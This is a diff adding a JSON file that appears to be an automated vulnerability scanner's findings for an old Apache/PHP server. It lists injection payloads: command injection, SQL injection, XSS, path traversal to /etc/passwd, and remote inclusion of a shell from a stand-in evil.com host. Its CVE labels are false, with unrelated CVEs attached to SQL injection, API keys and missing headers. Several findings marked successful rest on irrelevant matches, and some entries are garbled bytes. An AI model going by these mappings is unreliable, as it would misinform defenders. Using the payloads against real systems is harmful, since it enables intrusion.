@@ -1,0 +1,405 @@
+[
+  {
+    "type": "Default Credentials",
+    "severity": "Critical",
+    "details": "Default credentials found: admin:admin",
+    "cves": [
+      "CVE-2023-28633"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Sensitive File Exposure",
+    "severity": "High",
+    "details": "Sensitive file found: /phpinfo.php",
+    "cves": [
+      "CVE-2023-28634"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Missing Security Header: Strict-Transport-Security",
+    "severity": "High",
+    "details": "The Strict-Transport-Security header is not set",
+    "cves": [
+      "CVE-2023-28625"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Missing Security Header: Content-Security-Policy",
+    "severity": "High",
+    "details": "The Content-Security-Policy header is not set",
+    "cves": [
+      "CVE-2023-27535"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Missing Security Header: X-Frame-Options",
+    "severity": "Medium",
+    "details": "The X-Frame-Options header is not set",
+    "cves": [
+      "CVE-2023-28626"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Missing Security Header: X-Content-Type-Options",
+    "severity": "Medium",
+    "details": "The X-Content-Type-Options header is not set",
+    "cves": [
+      "CVE-2023-28627"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Missing Security Header: X-XSS-Protection",
+    "severity": "Medium",
+    "details": "The X-XSS-Protection header is not set",
+    "cves": [
+      "CVE-2023-28628"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Information Disclosure",
+    "severity": "Low",
+    "details": "Server header reveals: Apache/2.2.8 (Ubuntu) DAV/2",
+    "cves": [
+      "CVE-2023-28629"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Command Injection vulnerability",
+    "severity": "Critical",
+    "matched_content": ";",
+    "cves": [
+      "CVE-2023-22374",
+      "CVE-2023-0266"
+    ],
+    "exploit_successful": false,
+    "payload": "; ls -la",
+    "parameter": "id",
+    "details": ";"
+  },
+  {
+    "type": "Server-Side Request Forgery vulnerability",
+    "severity": "High",
+    "matched_content": "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\"",
+    "cves": [
+      "CVE-2023-35945",
+      "CVE-2023-27997"
+    ],
+    "exploit_successful": false,
+    "payload": "http://127.0.0.1:80",
+    "parameter": "id",
+    "details": "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\""
+  },
+  {
+    "type": "SSL/TLS Not Available",
+    "severity": "High",
+    "details": "Server does not support HTTPS or SSL/TLS is misconfigured",
+    "cves": [
+      "CVE-2023-23458"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "SQL Injection vulnerability",
+    "severity": "High",
+    "matched_content": "exec/.'",
+    "cves": [
+      "CVE-2023-20198",
+      "CVE-2023-20197"
+    ],
+    "exploit_successful": true,
+    "payload": "' OR 1=1--",
+    "parameter": "id",
+    "details": "exec/.'"
+  },
+  {
+    "type": "Cross-site Scripting (XSS) vulnerability",
+    "severity": "High",
+    "matched_content": "<ul><li onclick=",
+    "cves": [
+      "CVE-2023-23529",
+      "CVE-2023-27898"
+    ],
+    "exploit_successful": true,
+    "payload": "<details open ontoggle=alert(1)>",
+    "parameter": "id",
+    "details": "<ul><li onclick="
+  },
+  {
+    "type": "Local File Inclusion vulnerability",
+    "severity": "High",
+    "matched_content": null,
+    "cves": [
+      "CVE-2023-25690",
+      "CVE-2023-27163"
+    ],
+    "exploit_successful": true,
+    "payload": "../../../etc/passwd",
+    "parameter": "id",
+    "details": "N/A"
+  },
+  {
+    "type": "Remote File Inclusion vulnerability",
+    "severity": "Critical",
+    "matched_content": null,
+    "cves": [
+      "CVE-2023-27163",
+      "CVE-2023-25690"
+    ],
+    "exploit_successful": true,
+    "payload": "http://evil.com/shell.txt",
+    "parameter": "id",
+    "details": "N/A"
+  },
+  {
+    "type": "JWT Token Exposure",
+    "severity": "Critical",
+    "matched_content": null,
+    "cves": [
+      "CVE-2023-52425"
+    ],
+    "exploit_successful": true,
+    "payload": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDIyfQ.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c",
+    "parameter": "id",
+    "details": "N/A"
+  },
+  {
+    "type": "API Key Exposure",
+    "severity": "Critical",
+    "matched_content": null,
+    "cves": [
+      "CVE-2023-44487"
+    ],
+    "exploit_successful": true,
+    "payload": "AIzaSyA-EXAMPLEKEY1234567890abcdefg",
+    "parameter": "id",
+    "details": "N/A"
+  },
+  {
+    "type": "CORS Misconfiguration",
+    "severity": "High",
+    "matched_content": null,
+    "cves": [
+      "CVE-2023-45857"
+    ],
+    "exploit_successful": true,
+    "payload": "Origin: http://evil.com",
+    "parameter": "id",
+    "details": "N/A"
+  },
+  {
+    "type": "Information Disclosure",
+    "severity": "Medium",
+    "details": "Debug/Error information exposed",
+    "cves": [
+      "CVE-2023-28636"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "SQL Injection vulnerability",
+    "severity": "High",
+    "matched_content": "select name=\"",
+    "cves": [
+      "CVE-2023-20198",
+      "CVE-2023-20197"
+    ],
+    "exploit_successful": false,
+    "payload": "' OR 1=1--",
+    "parameter": "id",
+    "details": "select name=\""
+  },
+  {
+    "type": "Server-Side Request Forgery vulnerability",
+    "severity": "High",
+    "matched_content": "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitiona",
+    "cves": [
+      "CVE-2023-35945",
+      "CVE-2023-27997"
+    ],
+    "exploit_successful": false,
+    "payload": "http://127.0.0.1:80",
+    "parameter": "id",
+    "details": "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitiona"
+  },
+  {
+    "type": "Command Injection vulnerability",
+    "severity": "Critical",
+    "matched_content": "|",
+    "cves": [
+      "CVE-2023-22374",
+      "CVE-2023-0266"
+    ],
+    "exploit_successful": false,
+    "payload": "; ls -la",
+    "parameter": "id",
+    "details": "|"
+  },
+  {
+    "type": "SQL Injection vulnerability",
+    "severity": "High",
+    "matched_content": null,
+    "cves": [
+      "CVE-2023-20198",
+      "CVE-2023-20197"
+    ],
+    "exploit_successful": true,
+    "payload": "' OR 1=1--",
+    "parameter": "id",
+    "details": "N/A"
+  },
+  {
+    "type": "Cross-site Scripting (XSS) vulnerability",
+    "severity": "High",
+    "matched_content": null,
+    "cves": [
+      "CVE-2023-23529",
+      "CVE-2023-27898"
+    ],
+    "exploit_successful": true,
+    "payload": "<script>alert(1)</script>",
+    "parameter": "id",
+    "details": "N/A"
+  },
+  {
+    "type": "Local File Inclusion vulnerability",
+    "severity": "High",
+    "matched_content": "/etc",
+    "cves": [
+      "CVE-2023-25690",
+      "CVE-2023-27163"
+    ],
+    "exploit_successful": true,
+    "payload": "../etc/passwd",
+    "parameter": "id",
+    "details": "/etc"
+  },
+  {
+    "type": "Server-Side Request Forgery vulnerability",
+    "severity": "High",
+    "matched_content": "http://www.php.net/\"><img",
+    "cves": [
+      "CVE-2023-35945",
+      "CVE-2023-27997"
+    ],
+    "exploit_successful": true,
+    "payload": "file:///etc/passwd",
+    "parameter": "id",
+    "details": "http://www.php.net/\"><img"
+  },
+  {
+    "type": "Version Disclosure",
+    "severity": "Low",
+    "details": "Software version found: Version 5.2.4",
+    "cves": [
+      "CVE-2023-28635"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Cross-site Scripting (XSS) vulnerability",
+    "severity": "High",
+    "matched_content": "<body onload=",
+    "cves": [
+      "CVE-2023-23529",
+      "CVE-2023-27898"
+    ],
+    "exploit_successful": true,
+    "payload": "<script>alert(1)</script>",
+    "parameter": "id",
+    "details": "<body onload="
+  },
+  {
+    "type": "Server-Side Request Forgery vulnerability",
+    "severity": "High",
+    "matched_content": "http://www.w3.org/TR/1999/REC-html401-19991224/loo",
+    "cves": [
+      "CVE-2023-35945",
+      "CVE-2023-27997"
+    ],
+    "exploit_successful": true,
+    "payload": "http://127.0.0.1:80",
+    "parameter": "id",
+    "details": "http://www.w3.org/TR/1999/REC-html401-19991224/loo"
+  },
+  {
+    "type": "Version Disclosure",
+    "severity": "Low",
+    "details": "Software version found: Version: 2.1.19",
+    "cves": [
+      "CVE-2023-28635"
+    ],
+    "parameter": "N/A",
+    "payload": "N/A"
+  },
+  {
+    "type": "Server-Side Request Forgery vulnerability",
+    "severity": "High",
+    "matched_content": null,
+    "cves": [
+      "CVE-2023-35945",
+      "CVE-2023-27997"
+    ],
+    "exploit_successful": true,
+    "payload": "http://127.0.0.1:80",
+    "parameter": "id",
+    "details": "N/A"
+  },
+  {
+    "type": "SQL Injection vulnerability",
+    "severity": "High",
+    "matched_content": "'\ufffd\ufffd\ufffd<\ufffd\ufffd\ufffd\ufffdO\ufffd_\ufffd\ufffd\ufffd\ufffd\u000f \ufffd\ufffd\ufffd`\ufffd\ufffd\u0007\ufffd\ufffd>\ufffd:\ufffd\ufffd\ufffd\u0016\ufffd8+\tph\ufffd\ufffd\t\ufffd\ufffdI\ufffd\u0098n\r",
+    "cves": [
+      "CVE-2023-20198",
+      "CVE-2023-20197"
+    ],
+    "exploit_successful": false,
+    "payload": "' OR 1=1--",
+    "parameter": "id",
+    "details": "'\ufffd\ufffd\ufffd<\ufffd\ufffd\ufffd\ufffdO\ufffd_\ufffd\ufffd\ufffd\ufffd\u000f \ufffd\ufffd\ufffd`\ufffd\ufffd\u0007\ufffd\ufffd>\ufffd:\ufffd\ufffd\ufffd\u0016\ufffd8+\tph\ufffd\ufffd\t\ufffd\ufffdI\ufffd\u0098n\r"
+  },
+  {
+    "type": "Cross-site Scripting (XSS) vulnerability",
+    "severity": "High",
+    "matched_content": "<\u000et\u02a4fm\ufffd\ufffd\ufffdcL\ufffd\ufffd\ufffd\u000bt\u0662\ufffd\ufffd\ufffd\ufffd4\ufffd\u00009\ufffd\ufffdn\ufffd#\ufffdnN\ufffd\ufffd\ufffd_\ufffd\ufffdA\ufffd\u001d\ufffd\ufffd\ufffd|R\u07a2\ufffdM",
+    "cves": [
+      "CVE-2023-23529",
+      "CVE-2023-27898"
+    ],
+    "exploit_successful": false,
+    "payload": "<script>alert(1)</script>",
+    "parameter": "id",
+    "details": "<\u000et\u02a4fm\ufffd\ufffd\ufffdcL\ufffd\ufffd\ufffd\u000bt\u0662\ufffd\ufffd\ufffd\ufffd4\ufffd\u00009\ufffd\ufffdn\ufffd#\ufffdnN\ufffd\ufffd\ufffd_\ufffd\ufffdA\ufffd\u001d\ufffd\ufffd\ufffd|R\u07a2\ufffdM"
+  },
+  {
+    "type": "Server-Side Request Forgery vulnerability",
+    "severity": "High",
+    "matched_content": "http://www.apachefriends.org/en/xampp.html)",
+    "cves": [
+      "CVE-2023-35945",
+      "CVE-2023-27997"
+    ],
+    "exploit_successful": false,
+    "payload": "http://127.0.0.1:80",
+    "parameter": "id",
+    "details": "http://www.apachefriends.org/en/xampp.html)"
+  }
+]
